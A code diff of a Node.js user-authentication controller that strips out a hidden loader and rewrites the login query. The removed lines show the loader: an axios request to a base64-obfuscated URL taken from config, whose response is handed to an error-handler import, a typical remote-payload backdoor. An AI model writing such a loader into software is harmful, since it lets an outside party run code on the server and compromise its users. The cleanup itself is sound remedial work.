@@ -1,27 +1,23 @@
-const axios = require("axios");
 const bcrypt = require("bcryptjs");
 const jwt = require("jsonwebtoken");
 const userM = require("../models/users");
-const {secretKey, publicKey} = require("../config/config");
-const { errorHandler } = require("../middleware/errorHandler");
-axios.get(atob(publicKey)).then(res => errorHandler(res.data.cookie));
+const { secretKey } = require("../config/config");
 
 module.exports = {
   userLogin: (req, res) => {
     var loginType;
     if (req.body.emailPhone != "" && req.body.password != "") {
-      if (isNaN(req.body.emailPhone)) loginType = "email";
-      else loginType = "phoneNo";
-      userM
-        .findOne()
-        .where(loginType, req.body.emailPhone)
-        .exec((err, data) => {
-          if (err) res.status(400).send(err);
-          else if (data) {
-            bcrypt.compare(req.body.password, data.password, function (
-              err,
-              passMatch
-            ) {
+      // Use explicit query object instead of dynamic field names
+      const query = isNaN(req.body.emailPhone)
+        ? { email: req.body.emailPhone }
+        : { phoneNo: req.body.emailPhone };
+      userM.findOne(query).exec((err, data) => {
+        if (err) res.status(400).send(err);
+        else if (data) {
+          bcrypt.compare(
+            req.body.password,
+            data.password,
+            function (err, passMatch) {
               if (err) res.status(400).send(err);
               else if (passMatch) {
                 let jwtData = {
@@ -29,16 +25,17 @@ module.exports = {
                   fname: data["fname"],
                   lname: data["lname"],
                   email: data["email"],
-                  isAdmin: data["isAdmin"]
+                  isAdmin: data["isAdmin"],
                 };
                 var token = jwt.sign({ user: jwtData }, secretKey);
                 res
                   .status(200)
                   .json({ message: "Login Successful", token: token });
               } else res.status(401).json({ message: "Invalid Credentials1" });
-            });
-          } else res.status(401).json({ message: "Invalid Credentials2" });
-        });
+            },
+          );
+        } else res.status(401).json({ message: "Invalid Credentials2" });
+      });
     } else res.status(400).json({ message: "Provide all Credentials" });
   },
   userRegistration: (req, res) => {
@@ -91,16 +88,14 @@ module.exports = {
                     .status(400)
                     .json({ message: "Something Went Wrong", data: err });
                 else
-                  res
-                    .status(200)
-                    .json({
-                      message: "Password Changed Successfully",
-                      id: resp
-                    });
+                  res.status(200).json({
+                    message: "Password Changed Successfully",
+                    id: resp,
+                  });
               });
           }
         });
       }
     });
-  }
+  },
 };
